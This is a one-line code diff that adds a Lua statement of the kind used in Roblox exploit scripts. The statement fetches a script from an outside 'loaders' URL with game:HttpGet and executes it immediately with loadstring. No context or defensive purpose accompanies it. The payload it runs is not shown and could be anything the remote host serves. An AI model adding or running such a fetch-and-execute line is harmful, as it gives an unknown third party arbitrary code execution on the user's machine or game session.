@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://eternal-darkness.eu/loaders/4012adfa360716a78daeecd6aa788cb6.lua"))()
